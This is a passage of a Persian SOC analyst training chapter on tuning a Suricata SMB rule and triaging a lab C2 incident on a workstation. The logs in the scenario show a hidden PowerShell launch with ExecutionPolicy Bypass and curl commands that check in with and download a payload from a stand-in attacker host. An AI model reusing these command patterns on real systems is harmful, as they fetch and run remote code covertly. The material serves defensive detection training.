+```bash
+python3 ~/L1-05/L1-05-alert-noise-report.py ~/cases/tuning/so-1130023.ndjson --critical 10.10.10.10 --min-alerts 1
+```
+
+```text
+L1-05 alert noise report  files=1  bad_lines=0
+      sid alerts  srcs  dsts   hours top_pair  name
+  1130023     22     2     2    46.6     50%  L1-05 SMB executable file transferred inside LAN
+           top sources : 10.10.10.22 (13), 10.10.10.21 (9)
+           top dests   : 10.10.10.10 (20), 10.10.10.21 (2)
+           hint        : mixed: read samples of each top pair. Consider threshold type limit, track by_src, to keep one alert per host per period.
+```
+
+- دو مبدأ، دو مقصد. 20 تا از 22 به DC01.
+- دو alert ‏WS02 به WS01 هم هست. این‌ها در نگاه اول گم می‌شوند.
+
+**قدم 2 : نمونه‌ی هر جفت را بخوان.** در Hunt :
+
+```text
+rule.uuid:1130023 | groupby source.ip destination.ip network.data.decoded
+```
+
+- ‏WS01 و WS02 به DC01 : نام فایل `Sysmon64.exe`، زمان‌ها همه چند ثانیه بعد از boot هر host. علت : `L1-03-Install-SysmonStartup.ps1` در هر boot ‏hash ‏`\\DC01\Deploy$\Sysmon\Sysmon64.exe` را با manifest چک می‌کند، و برای hash باید فایل را بخواند. snapshot و rollback‌های lab یعنی boot زیاد.
+- ‏WS02 به WS01، 2026-12-10 14:22 : نام فایل `procexp64.exe`. در Wazuh روی WS01، ‏4624 ‏logon نوع 3 از CORP\it.admin از 10.10.10.22 همان لحظه. ‏IT ابزار Process Explorer را روی `\\WS01\C$\Tools` کپی کرده. مجاز است، ولی **دقیقاً** شکل T1570 را دارد.
+
+هر دو جفت benign true positive هستند. ولی دومی همان چیزی است که rule برایش ساخته شده.
+
+**قدم 3 : گزینه‌ها را بسنج.**
+
+| گزینه | نتیجه برای Sysmon64.exe | نتیجه برای ابزاری که مهاجم به ADMIN$ ‏DC01 کپی کند | حکم |
+|---|---|---|---|
+| ‏disable کردن 1130023 | ساکت | **کور** | رد |
+| ‏suppress ‏by_dst ‏10.10.10.10 | ساکت | **کور**. هر exe به DC01 | رد. این همان اشتباه کلاسیک است |
+| ‏suppress ‏by_src برای WS01 و WS02 | ساکت | کور برای هر حرکتی از این دو workstation | رد |
+| ‏threshold ‏limit، by_src، 1 در ساعت | کم، نه صفر | دیده می‌شود، ولی اگر Sysmon64.exe همان ساعت آمده باشد، alert مهاجم بلعیده می‌شود | قابل قبول ولی ضعیف |
+| ‏modify : استثنای دقیق نام `sysmon64.exe` + ‏rule همراه 1130024 | ساکت | دیده می‌شود | **انتخاب** |
+| رفع ریشه : اسکریپت startup فقط در صورت تغییر manifest فایل را بخواند | ساکت | دیده می‌شود | خوب، ولی integrity check هر boot را از دست می‌دهی. فعلاً نه |
+
+ریسک باقی‌مانده‌ی گزینه‌ی انتخابی : مهاجم ابزارش را `Sysmon64.exe` بنامد.
+‏rule ‏1130024 همین را می‌پوشاند : ‏`Sysmon64.exe` به هر مقصدی جز DC01. اسم Sysmon64.exe روی DC01 تنها جایی است که مشروع است.
+باقی‌مانده‌ی نهایی : ابزار مهاجم به نام Sysmon64.exe **روی خود DC01**. این را در ticket tuning می‌نویسی و به detection سمت host (Sysmon 11 روی DC01 برای فایل جدید در Deploy$، فصل L1-07) می‌سپاری.
+
+**قدم 4 : اثر را آفلاین ببین.** قبل از تغییر در SO، روی SRV-LNX01 با PCAP یک boot و PCAP کپی ‏procexp :
+
+```bash
+suricata -r ~/cases/tuning/boot-and-copy.pcap -S ~/L1-05/L1-05-suricata.rules -l /tmp/t1 -k none --set vars.address-groups.HOME_NET="[10.10.10.0/24]"
+jq -r 'select(.event_type=="alert") | [.alert.signature_id, .src_ip, .dest_ip] | @tsv' /tmp/t1/eve.json | sort | uniq -c
+```
+
+‏rev 2 را در یک کپی از فایل rule از حالت comment بیرون بیاور و rev 1 را comment کن، بعد همین را دوباره اجرا کن.
+انتظار : rev 1 هر دو را می‌دهد؛ rev 2 فقط `procexp64.exe` را. 1130024 هیچ‌کدام را (چون Sysmon64.exe فقط از DC01 خوانده شده).
+برای مقایسه، `L1-05-threshold.conf` گزینه‌های A و B را دارد. B را فعال کن و ببین procexp چطور هنوز می‌آید ولی هر چیزی به DC01 ناپدید می‌شود.
+
+**قدم 5 : در SO اعمال کن.** در Detections، rule ‏1130023، تب TUNING، دکمه‌ی آبی +، نوع Modify :
+- ‏regex : `endswith; classtype`
+- ‏value : `endswith; content:!"sysmon64.exe"; nocase; classtype`
+
+‏override با regex بخشی از متن rule را عوض می‌کند. انتخاب `endswith; classtype` به این خاطر است که در rule فقط یک بار می‌آید.
+فیلدهای دقیق فرم Modify در 2.4.211 (نام دو فیلد، نیاز به escape) را ندیده‌ام. قبل از ذخیره، پیش‌نمایش rule را بخوان (بخش 10).
+بعد rev را هم با یک Modify دوم یا در توضیح override بالا ببر تا alert‌های قبل و بعد قابل تفکیک باشند.
+
+**قدم 6 : ثبت.** در ticket tuning :
+
+```text
+Tuning      : SID 1130023 Modify override, exclude file name sysmon64.exe; companion SID 1130024 enabled
+Reason      : 20/22 alerts in 46.6 h = Sysmon64.exe hash check at boot (L1-03 startup script), BTP
+Kept        : all other .exe over SMB, incl. to DC01 (e.g. procexp64.exe WS02->WS01 2026-12-10 14:22)
+Residual    : tool named Sysmon64.exe placed on DC01 itself -> host-side detection (L1-07)
+Test        : offline PCAP boot-and-copy.pcap, sha256 in case folder; positive test after deploy
+Owner       : you      Review date : 2027-01-11
+```
+
+**قدم 7 : ثابت کن هنوز می‌بینی.** بعد از اعمال، تست مثبت :
+روی WS02 با CORP\it.admin، یک exe بی‌خطر (مثلاً `C:\Windows\System32\whoami.exe`) را به `\\WS01\C$\Temp\` کپی کن.
+در Alerts باید 1130023 با نام `whoami.exe` بیاید.
+بعد WS01 را reboot کن. 1130023 برای Sysmon64.exe نباید بیاید.
+تا این دو تست انجام نشده، tuning کامل نیست.
+
+### 3.13 پاک‌سازی
+
+- ‏WS02 : `.\L1-05-Invoke-UaSimulation.ps1 -Stop`.
+- ‏DC01 : `.\L1-05-Set-LabDnsZone.ps1 -Remove`.
+- ‏Kali : سرور را با Ctrl+C ببند. `/root/l105-access.log` را برای مقایسه نگه دار.
+- ‏WS01 : `Remove-Item \\WS01\C$\Temp\whoami.exe` بعد از تست مثبت.
+- ‏SO : ‏rule‌های 1130021 و 1130022 (IOC‌های lab) را بعد از بخش 4 غیرفعال کن. 1130020، 1130023 با override و 1130024 می‌مانند.
+- ‏Wazuh : rule‌ها و کانال Defender می‌مانند. بخشی از lab هستند.
+- ‏snapshot ‏`pre_l105` را بعد از بخش 4 پاک کن، یا اگر چیزی خراب شد، به آن برگرد. بعد as-built را به‌روز کن.
+
+## 4. سناریوی عملی : ‏User-Agent بدافزار روی WS01
+
+### 4.1 صورت مسئله
+
+جمعه 11 دسامبر 2026، شیفت روز.
+در این سناریو فرض کن 10.10.99.0/24 «اینترنت» است و 10.10.99.5 یک سرور ناشناس بیرونی.
+هیچ change record ای برای امروز ثبت نشده.
+
+ساعت 10:04 این ticket در صف تو است :
+
+```text
+Ticket ID        : T-1046
+Title            : L1-05 USER_AGENTS legacy MSIE 6.0 UA on WS01 - 10.10.10.21 -> 10.10.99.5:80
+Severity         : P3 (initial, from rule)
+Status           : New
+Alert time (UTC) : 2026-12-11T10:02:31Z
+Source           : Security Onion so01, SOC Alerts, rule.uuid 1130020, count 2 at creation
+```
+
+‏WS01 کامپیوتر m.ahmadi است، کاربر عادی بدون دسترسی admin (L1-03).
+صف شلوغ است. تو ticket را 10:31 برمی‌داری (ack).
+همکارت در شیفت، s.karimi، هم alert را دیده و می‌گوید «یک نگاه سریع به سرور می‌اندازم». تو مشغولی و جواب نمی‌دهی.
+
+### 4.2 خواسته‌ها
+
+1. ثابت یا رد کن : WS01 ‏compromise شده؟ هر جمله با evidence.
+2. ‏timeline با UTC، از اولین فعالیت تا لحظه‌ی verdict.
+3. دامنه : host دیگری درگیر است؟
+4. ‏verdict، severity نهایی و اقدام، طبق L1-01. سقف زمان Tier 1 ‏15 دقیقه تا verdict یا escalate است (`L1-01-triage-checklist.md`).
+5. ‏alert‌هایی که در طول کار اضافه می‌شوند هم verdict می‌خواهند.
+
+### 4.3 حل
+
+**گام 1 : ‏alert چه ادعایی دارد (10:31).**
+همان rule بخش 3.5. ادعا : «WS01 رشته‌ی MSIE 6.0 روی Windows XP را در UA فرستاد.»
+هیچ ادعایی درباره‌ی جواب سرور، فایل یا process ندارد.
+‏WS01 یک Windows 11 24H2 است. هیچ مرورگری روی آن چنین UA ای نمی‌فرستد. پس فرستنده مرورگر نیست، یا مرورگری است که UA را جعل کرده.
+
+**گام 2 : اتصال (10:32).** ‏Correlate روی اولین alert :
+
+```text
+@timestamp 2026-12-11T10:02:31.125Z  event.dataset conn  log.id.uid CqT1aB3xY7kL2mN9p4
+10.10.10.21:51744 -> 10.10.99.5:80  network.protocol http  event.duration 0.0109
+client.bytes 152  server.bytes 130  connection.state SF  connection.history ShADadfF
+network.community_id 1:9fGv2sKq7nZ1xP4wB8cR0tY3mLo=
+```
+
+اتصال کامل شد و سرور جواب داد.
+
+**گام 3 : جواب سرور و فایل (10:33).**
+
+```text
+event.dataset:http AND source.ip:10.10.10.21 AND destination.ip:10.10.99.5
+```
+
+```text
+@timestamp                 http.uri                  http.status_code  file.resp_mime_types  log.id.resp_fuids   log.id.uid
+2026-12-11T10:02:31.128Z   /gate.php?h=WS01&v=2.4    200               text/plain            Fq0aZ7cV3bN6mS1dK8  CqT1aB3xY7kL2mN9p4
+2026-12-11T10:02:32.214Z   /dl/kb5071959.bin         200               text/plain            FhX2kq3SgV0n1P7aZ9  CW8sE0rT5yU2iO6pA1
+2026-12-11T10:07:29.402Z   /gate.php?h=WS01&v=2.4    200               text/plain            Fs4nB1xQ8wE2rT5yU7  Ck3vX8bN1mQ5wE9rT2
+...
+```
+
+‏file برای دانلود :
+
+```text
+log.id.fuid FhX2kq3SgV0n1P7aZ9  log.id.uid CW8sE0rT5yU2iO6pA1  file.source HTTP  file.bytes.total 68
+hash.md5 44d88612fea8a8f36de82e1278abb02f  hash.sha1 3395856ce81f2b7382dee72602f798b642f14140
+```
+
+در این سناریو `kb5071959.bin` نقش payload مرحله‌ی دوم را دارد. در lab جایش فایل تست EICAR است، پس hash آن را می‌بینی.
+‏verdict نباید به «payload خطرناک بود یا نه» تکیه کند. چیزی که مهم است این است که یک process روی WS01 فایلی را از سرور ناشناس گرفت و به دیسک نوشت.
+
+**گام 4 : ریتم (10:40).**
+
+```text
+event.dataset:conn AND destination.ip:10.10.99.5 AND @timestamp:>="2026-12-11T09:00:00Z" | groupby source.ip
+```
+
+```text
+Count  source.ip
+9      10.10.10.21
+```
+
+زمان‌های شروع اتصال WS01، با فاصله از قبلی :
+
+| ‏@timestamp (UTC) | ‏uri | فاصله (ثانیه) |
+|---|---|---|
+| 10:02:31.125 | ‏/gate.php | – |
+| 10:02:32.209 | ‏/dl/kb5071959.bin | 1 |
+| 10:07:29.398 | ‏/gate.php | 297 |
+| 10:12:47.061 | ‏/gate.php | 318 |
+| 10:17:38.770 | ‏/gate.php | 292 |
+| 10:22:55.213 | ‏/gate.php | 316 |
+| 10:28:01.954 | ‏/gate.php | 307 |
+| 10:33:12.488 | ‏/gate.php | 311 |
+| 10:38:06.317 | ‏/gate.php | 294 |
+
+- میانه حدود 300 ثانیه، با jitter حدود 10 درصد. همان عدد `OK sleep=300` که سرور در جواب گفت (PCAP، گام 6).
+- این ریتم یک check-in خودکار است، نه کلیک انسان.
+- ‏check-in‌ها **بعد از** دانلود ادامه دارند. هر چه روی WS01 درخواست می‌فرستد، هنوز زنده است.
+
+**گام 5 : یک alert تازه (10:41).**
+در Alerts یک سطر جدید برای همان SID :
+
+```text
+2026-12-11T10:41:07.583Z  1130020  10.10.10.30:41822 -> 10.10.99.5:80
+```
+
+‏SRV-LNX01؟ آلودگی دوم؟
+‏http همان اتصال :
+
+```text
+@timestamp 2026-12-11T10:41:07.580Z  source.ip 10.10.10.30  http.virtual_host dl.kb-update-check.test
+http.uri /gate.php?h=WS01&v=2.4   http.useragent Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)   http.status_code 200
+```
+
+‏uri می‌گوید `h=WS01`، ولی مبدأ SRV-LNX01 است.
+یک نفر URL ‏check-in ‏WS01 را با همان UA از SRV-LNX01 تکرار کرده.
+از s.karimi می‌پرسی. جواب : «با curl و همان UA زدم که ببینم سرور چه برمی‌گرداند.»
+در Wazuh، journal و auditd ‏SRV-LNX01 در 10:41:07، دستور `curl -s -A "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" "http://dl.kb-update-check.test/gate.php?h=WS01&v=2.4"` با کاربر s.karimi تأییدش می‌کند. (اینکه execve کامل در lab تو ثبت شود به rule‌های auditd ‏BASE-02 بستگی دارد.)
+
+‏verdict این alert : benign true positive. rule درست fire شد، و عامل انسان مجاز بود.
+ولی کار اشتباه بود، به سه دلیل :
+- سرور حالا یک check-in با `h=WS01` از IP دیگری دیده. مهاجم واقعی از همین می‌فهمد کسی در حال بررسی است.
+- اگر سرور بر اساس `h=` دستور می‌داد، s.karimi دستور WS01 را روی سرور تحلیل گرفته بود.
+- داده‌ی hunt آلوده شد : از این لحظه «همه‌ی host‌هایی که با سرور حرف زده‌اند» یک host بی‌گناه دارد که باید با توضیح کنار گذاشته شود.
+این را در ticket می‌نویسی، نه برای سرزنش، برای این‌که در گزارش Tier 2 دلیل این سطر روشن باشد.
+
+**گام 6 : PCAP (10:34، بعد از گام 3 و قبل از گام 4).**
+ترتیب واقعی کارت این است : به‌محض این‌که در گام 3 دیدی فایلی منتقل شده، PCAP را می‌گیری (بخش 6.6). ریتم و دامنه صبر می‌کنند، PCAP نه.
+‏PCAP دو stream اول را می‌گیری و hash می‌کنی :
+
+```bash
+mkdir -p ~/cases/T-1046 && chmod 700 ~/cases/T-1046
+scp admin@10.10.10.60:/tmp/t1046-ws01.pcap ~/cases/T-1046/
+sha256sum ~/cases/T-1046/t1046-ws01.pcap | tee ~/cases/T-1046/evidence.sha256
+bash ~/L1-05/L1-05-nsm-pivot.sh ~/cases/T-1046/t1046-ws01.pcap 10.10.10.21 10.10.99.5 80 ~/cases/T-1046
+```
+
+‏stream اول :
+
+```text
+GET /gate.php?h=WS01&v=2.4 HTTP/1.1
+Host: dl.kb-update-check.test
+User-Agent: Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)
+Accept: */*
+
+HTTP/1.0 200 OK
+Server: nginx 
+Date: Fri, 11 Dec 2026 10:02:31 GMT
+Content-Type: text/plain
+Content-Length: 12
+
+OK sleep=300
+```
+
+- ‏`h=WS01` : نام host در URL. سرور client‌هایش را با نام می‌شناسد. همین در گام 5 لو داد که درخواست 10:41 تکرار است.
+- ‏`v=2.4` : نسخه‌ی client. یک IOC رفتاری، کنار UA.
+- ‏`OK sleep=300` : سرور به client می‌گوید هر 300 ثانیه. با ریتم گام 4 می‌خواند.
+- ‏`Accept: */*` بدون Accept-Language و Accept-Encoding : مرورگر واقعی این‌طور نمی‌فرستد. curl می‌فرستد.
+
+‏stream دوم همان شکل 3.9 را دارد، با SHA256 ‏`275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f`.
+
+**گام 7 : host (10:36).** در Wazuh، WS01، بازه‌ی 09:30 تا 10:45 :
+
+```text
+agent.name:WS01 AND (rule.id:(101500 OR 101501 OR 101502 OR 101510 OR 101511) OR data.win.eventdata.image:*wscript.exe OR data.win.eventdata.parentImage:*wscript.exe)
+```
+
+‏process tree بازسازی‌شده از Sysmon 1 و 11 :
+
+```text
+09:57:40.611  explorer.exe (4412)
+09:57:40.633  └─ wscript.exe (6120)  "C:\Windows\System32\WScript.exe" "C:\Users\m.ahmadi\Downloads\Scan_20261211.js"
+09:57:43.902     ├─ [Sysmon 11] TargetFilename C:\Users\m.ahmadi\AppData\Local\KbUpd\kbupd.ps1
+09:57:44.157     └─ powershell.exe (7136)  -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Users\m.ahmadi\AppData\Local\KbUpd\kbupd.ps1"
+10:02:31.118        ├─ curl.exe (5528)  -s -m 10 -A "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" "http://dl.kb-update-check.test/gate.php?h=WS01&v=2.4"
+10:02:32.203        ├─ curl.exe (2904)  -s -m 10 -A "..." -o "C:\Users\m.ahmadi\AppData\Local\KbUpd\kb5071959.bin" "http://dl.kb-update-check.test/dl/kb5071959.bin"
+10:07:29.391        ├─ curl.exe (8120)  ... gate.php ...
+                    └─ ... هر حدود 300 ثانیه یک curl.exe
+```
+
+و :
+
+```text
+10:02:31.121  Sysmon 22  curl.exe (5528)  QueryName dl.kb-update-check.test  QueryResults ::ffff:10.10.99.5;
+10:02:31.125  Sysmon 3   curl.exe (5528)  10.10.10.21:51744 -> 10.10.99.5:80
+10:02:32.611  Defender 1116  Virus:DOS/EICAR_Test_File  Path file:_C:\Users\m.ahmadi\AppData\Local\KbUpd\kb5071959.bin  Process Name C:\Windows\System32\curl.exe
+10:02:32.627  Defender 1117  action Quarantine
+```
+
+خواندنش :
+- اولین فعالیت 09:57:40 است، نه 10:02:31. حلقه 300 ثانیه صبر کرد، بعد اولین تماس را گرفت. زمان alert = زمان اولین تماس شبکه، نه زمان آلودگی.
+- ‏`wscript.exe` با یک `.js` از Downloads : کاربر یک فایل JavaScript را باز کرد (T1204.002 و T1059.007). منبع آن فایل (ایمیل؟ مرورگر؟) هنوز معلوم نیست. این کار Tier 2 و روش L1-04 است.
+- ‏powershell با `-WindowStyle Hidden -ExecutionPolicy Bypass` از AppData کاربر (T1059.001).
+- هر curl فرزند همان PID ‏7136 است. پس process ای که باید متوقف شود 7136 است، نه curl‌ها که چند میلی‌ثانیه زنده‌اند.
+- ‏Defender فقط فایل را گرفت. ‏wscript، ‏kbupd.ps1 و PID ‏7136 را نه. check-in‌های 10:07 تا 10:38 همین را ثابت می‌کنند.
+
+**گام 8 : دامنه (10:44).** ‏hunt هفت روز گذشته :
+
+```text
+http.useragent:"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" | groupby source.ip
+event.dataset:dns AND dns.query.name:*kb-update-check.test | groupby source.ip
+event.dataset:conn AND destination.ip:10.10.99.5 | groupby source.ip destination.port
+```
+
+```text
+source.ip     destination.port  Count  توضیح
+10.10.10.22   80                7      2026-12-09 08:31 تا 08:36، CHG-L105-01 (تمرین L1-05)، خارج از scope
+10.10.10.21   8080              1      2026-12-05 11:36، canary ‏L1-03 بخش 3.14، خارج از scope
+10.10.10.21   80                10     2026-12-11 از 10:02 تا الان، T-1046
+10.10.10.30   80                1      2026-12-11 10:41:07، curl ‏s.karimi، گام 5
+```
+
+- هر سطر خارج از scope یک سند دارد : change record، فصل L1-03، و توضیح همکار. «یادم هست تست بود» سند نیست.
+- هیچ host دیگری `kb-update-check.test` را نپرسیده.
+- هیچ اتصالی از 10.10.99.5 به LAN نیست.
+- ‏`Scan_20261211.js` روی host دیگری؟ این را از شبکه نمی‌شود دید. Tier 2 با Sysmon 11 روی همه‌ی host‌ها می‌گردد.
+
+**گام 9 : verdict (10:46).**
+
+‏True Positive.
+‏WS01 در context کاربر m.ahmadi ‏compromise شده : یک اسکریپت PowerShell پنهان که با باز کردن یک فایل `.js` اجرا شد، هر 300 ثانیه با یک سرور بیرونی check-in می‌کند و یک payload دانلود کرده. payload را Defender ‏quarantine کرد، ولی کانال هنوز فعال است.
+
+چه چیزی این verdict را رد می‌کرد، اگر بود :
+- ‏`http.status_code` ‏404 یا اتصال `S0` و `REJ` : درخواست بود، جواب نبود.
+- والد curl یک ابزار مدیریتی ثبت‌شده با change record.
+- یک check-in و بعد سکوت، با process ای که دیگر وجود ندارد.
+- ‏UA از یک نرم‌افزار شناخته‌شده‌ی قدیمی روی host، با مسیر نصب در Program Files و سابقه‌ی ماه‌ها.
+
+‏severity : از P3 به P2. کانال فعال روی یک workstation، بدون نشانه‌ی privilege یا lateral movement. طبق L1-01 «alert تأییدشده با فعالیت ادامه‌دار» escalate فوری می‌خواهد.
+
+**گام 10 : اقدام (10:47).**
+‏escalate به Tier 2 با ticket کامل.
+پیشنهاد containment، با تصمیم Tier 2 :
+- ‏isolate شبکه‌ی WS01. قبل از آن، اگر Tier 2 حافظه می‌خواهد (L2-03)، اول memory capture.
+- process ‏7136 را kill نکن قبل از تصمیم Tier 2. ‏kill، evidence حافظه را از بین می‌برد و اگر persistence دیگری هست، فقط یک شاخه را قطع کرده‌ای.
+- ‏block ‏10.10.99.5 و `kb-update-check.test` روی FW01 و DNS، **بعد** از scope. block زودتر یعنی مهاجم می‌فهمد و ممکن است کانال دوم را فعال کند، در حالی که تو هنوز نمی‌دانی کانال دوم کجاست.
+- از کنسول SO روی WS01 کار نکن. در lab مرورگر analyst روی WS01 است (L1-03). تا وقتی WS01 مشکوک است، از کنسول Proxmox یا host دیگری به SO وصل شو.
+
+‏ticket، بخش‌های اصلی :
+
+```text
+Ticket ID        : T-1046
+Title            : Active HTTP check-in from hidden PowerShell on WS01 - m.ahmadi - 10.10.99.5
+Severity         : P3 -> P2 (confirmed active channel after payload download)
+Status           : Escalated
+Alert time (UTC) : 2026-12-11T10:02:31Z   Ack: 10:31:00Z   Verdict: 10:46:00Z
+
+1. SUMMARY
+   wscript.exe ran C:\Users\m.ahmadi\Downloads\Scan_20261211.js at 09:57:40, which started a hidden
+   PowerShell (PID 7136). From 10:02:31 it checks in every ~300 s to dl.kb-update-check.test (10.10.99.5:80)
+   with a fake MSIE6/XP User-Agent. One payload (68 B) downloaded 10:02:32, quarantined by Defender.
+   Check-ins continue (last seen 10:43:20).
+
+4. EVIDENCE
+   - 10:02:31.214 SO alert 1130020, community_id 1:9fGv2sKq7nZ1xP4wB8cR0tY3mLo=
+   - 10:02:31.125 Zeek conn uid CqT1aB3xY7kL2mN9p4 SF 152/130 B
+   - 10:02:32.214 Zeek http /dl/kb5071959.bin 200, file fuid FhX2kq3SgV0n1P7aZ9 md5 44d88612...
+   - PCAP t1046-ws01.pcap, sha256 in ~/cases/T-1046/evidence.sha256; payload sha256 275a021b...
+   - 09:57:40-10:02:32 Sysmon 1/11/22/3 on WS01, process tree explorer>wscript>powershell 7136>curl
+   - 10:02:32 Defender 1116/1117 quarantine of kb5071959.bin
+   - 10 conns 10:02-10:43, median interval ~300 s
+   Queries used: (Hunt and Wazuh queries of steps 2-8, copy-paste)
+
+5. ANALYSIS
+   Did it happen: yes (network + host agree).  Did it succeed: download yes, payload blocked, channel active.
+   Scope: only WS01. 10.10.10.30 10:41:07 = analyst curl (s.karimi), BTP, see 8.
+   ATT&CK v20.1: T1204.002, T1059.007, T1059.001, T1071.001, T1105
+
+6. VERDICT : True Positive. Hidden PowerShell C2-like check-in, active.
+
+7. ACTIONS
+   Recommended: memory capture (Tier 2 decision), then network isolation of WS01; block 10.10.99.5 and
+   kb-update-check.test after scoping; source of Scan_20261211.js (mail/browser) -> L1-04 method.
+   Escalated to: Tier 2 at 10:47:00Z
+
+8. NOT CHECKED / OPEN QUESTIONS
+   - Origin of Scan_20261211.js (MotW / Zone.Identifier, mail logs)
+   - Other persistence on WS01 (Run keys, tasks)  - Tier 2
+   - 10:41:07 request from SRV-LNX01 by analyst: may have alerted the operator. Server response not used.
+
+9. IOCs
+   dl.kb-update-check.test | 10.10.99.5:80 | /gate.php?h=<host>&v=2.4 | /dl/kb5071959.bin
+   UA "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" | %LOCALAPPDATA%\KbUpd\kbupd.ps1
+   Scan_20261211.js | md5 44d88612fea8a8f36de82e1278abb02f (lab stand-in payload)
+```
+
+### 4.4 ‏timeline
+
+| زمان (UTC) | منبع | رخداد |
+|---|---|---|
+| 09:57:40.633 | ‏Sysmon 1، WS01 | ‏wscript.exe فایل `Scan_20261211.js` را از Downloads اجرا کرد |
+| 09:57:43.902 | ‏Sysmon 11 | ‏`kbupd.ps1` در `%LOCALAPPDATA%\KbUpd` نوشته شد |
+| 09:57:44.157 | ‏Sysmon 1 | ‏powershell.exe پنهان، PID ‏7136 |
+| 10:02:31.121 | ‏Sysmon 22 و Zeek dns | ‏`dl.kb-update-check.test` به 10.10.99.5 |
+| 10:02:31.125 | ‏Zeek conn | اولین check-in، SF |
+| 10:02:31.214 | ‏SO alert ‏1130020 | ‏UA قدیمی |
+| 10:02:32.214 | ‏Zeek http و file | دانلود 68 بایت |
+| 10:02:32.611 | ‏Defender 1116 و 1117 | ‏detection و quarantine |
+| 10:04 | ‏ticket | ‏T-1046 ساخته شد |
+| 10:07:29 تا 10:43:20 | ‏Zeek conn | هشت check-in دیگر، حدود هر 300 ثانیه |
+| 10:31 | ‏ticket | ‏ack |
+| 10:41:07 | ‏Zeek http و alert | ‏curl همکار از SRV-LNX01، BTP |
+| 10:46 | ‏ticket | ‏verdict ‏TP |
+| 10:47 | ‏ticket | ‏escalate به Tier 2 |
+
+### 4.5 تأیید
+
+جواب تو درست است اگر :
+- هر ردیف timeline به یک رکورد با زمان و منبع اشاره کند.
+- ‏verdict بدون استفاده از msg ‏rule قابل دفاع باشد. یعنی اگر rule ‏1130020 را حذف کنی، evidence همچنان همان نتیجه را بدهد.
+- ‏alert ‏10:41 جدا شده و توضیح داشته باشد.
+- ‏quarantine را پایان حادثه حساب نکرده باشی.
+- بدانی بعد از isolation، check-in‌ها در Zeek باید قطع شوند. اگر نشدند، isolation کار نکرده.
+
+## 5. اشتباه‌های رایج و نکته‌های میدانی
+
+- ‏verdict از روی msg : ‏msg را نویسنده‌ی rule نوشته. «MALWARE» در msg یعنی نویسنده چنین فکری داشته، نه این‌که ترافیک تو بدافزار است.
+- ‏source در alert یعنی مهاجم : در rule‌های `to_client` مثل canary ‏2100498 در L1-03، source سرور است و destination قربانی. جهت را از `flow` و `target` بخوان.
+- جست‌وجو با نام فیلد خام Zeek در SO : ‏`http.host`، `http.user_agent`، `event.dataset:files` در SO 2.4 چیزی برنمی‌گردانند. جواب خالی را «ترافیکی نبود» نخوان. اول یک رکورد را باز کن و نام فیلد را ببین.
+- اعتماد به Content-Type و پسوند : هر دو را سرور تعیین می‌کند. ‏`file.mime_type` ‏Zeek از محتواست.
+- فراموش کردن PCAP تا آخر کار : ‏PCAP اولین چیزی است که از بین می‌رود. اگر alert مهم است، اول PCAP را بگیر و hash کن، بعد تحلیل.
+- ‏curl از داخل شبکه به زیرساخت مهاجم : هم مهاجم را خبر می‌کند، هم داده را آلوده می‌کند. اگر واقعاً باید محتوای سرور را ببینی، از سرویس sandbox تأییدشده یا زیرساخت جدا و بی‌نام، با تأیید Tier 2، و هرگز با شناسه‌ی قربانی.
+- یکی گرفتن «Zeek رکورد ندارد» با «اتصالی نبود» : ‏packet loss روی sensor، offload روی tap، یا BPF. ‏`so-status` و آمار Zeek را ببین.
+- ‏suppress روی یک IP مهم برای ساکت کردن یک فایل : بخش 3.12.
+- ‏tuning بدون تست مثبت : تا وقتی ثابت نکرده‌ای rule هنوز رفتار اصلی را می‌گیرد، tuning را تمام‌شده حساب نکن.
+- ‏escalate از نمای group‌شده : case فقط خلاصه را می‌گیرد.
+- ‏lookup به Google یا VirusTotal از منوی SO با داده‌ی مشتری : ‏hash عمومی بله، URL داخلی و نام host نه.
+- ‏DNS از DC01 به forwarder : مبدأ DC01 است چون DC01 ‏resolver همه است. ‏host واقعی پرسنده را در query از client به DC01 یا در Sysmon 22 پیدا کن.
+- اعتماد کامل به hash شبکه : اگر Zeek همه‌ی بایت‌ها را ندیده (`file.bytes.seen` کمتر از total)، hash یا ساخته نمی‌شود یا ناقص است.
+
+## 6. بینش‌های senior در برابر junior
+
+### 6.1 ‏quarantine یعنی فایل، نه حادثه
+
+موقعیت : ‏alert شبکه برای دانلود، و چند ثانیه بعد Defender 1117 با action ‏Quarantine.
+‏junior : «AV گرفتش. محتوا شد. می‌بندم.»
+‏senior : می‌پرسد چه چیزی فایل را آورد و آیا آن چیز هنوز کار می‌کند. در conn ‏Zeek دنبال اتصال‌های **بعد از** quarantine می‌گردد، و در Sysmon 1 دنبال والد process دانلودکننده.
+چرا : AV روی فایل کار می‌کند. loader، اسکریپت یا process ای که فایل را گرفت معمولاً چیزی نیست که AV دیده باشد.
+درس : بعد از هر quarantine، یک سؤال : «ارتباط بعدش قطع شد؟»
+
+### 6.2 ‏curl ای که همکار زد
+
+موقعیت : ‏alert برای یک URL مشکوک. یک analyst برای «دیدن جواب» همان URL را با همان UA از یک سرور داخلی می‌زند.
+‏junior : کار را بی‌خطر می‌داند، چون «فقط یک GET است».
+‏senior : هرگز از شبکه‌ی پایش‌شده و با شناسه‌ی قربانی به زیرساخت مهاجم سر نمی‌زند. اگر محتوا لازم است، از PCAP می‌خواند. PCAP جواب سرور به خود قربانی را دارد، که دقیق‌ترین نسخه است.
+چرا : سرور C2 log دارد. یک check-in تکراری از IP دیگر یعنی «پیدایت کردیم». و سرور ممکن است به درخواست تو tasking بدهد یا جواب متفاوتی بدهد.
+درس : جواب سرور در PCAP هست. سراغ سرور نرو.
+
+### 6.3 ‏suppress روی DC
+
+موقعیت : یک rule ‏SMB executable روزی ده‌ها بار برای یک فایل از DC fire می‌شود.
+‏junior : در Detections یک Suppress با `by_dst` و IP ‏DC01 می‌سازد. صف ساکت می‌شود.
+‏senior : اول می‌پرسد rule برای چه رفتاری ارزش دارد : کپی ابزار به admin share، که مهم‌ترین مقصدش DC است. بعد باریک‌ترین استثنا را روی خود الگو (نام فایل) می‌گذارد و برای نامی که استثنا شد یک rule همراه می‌نویسد.
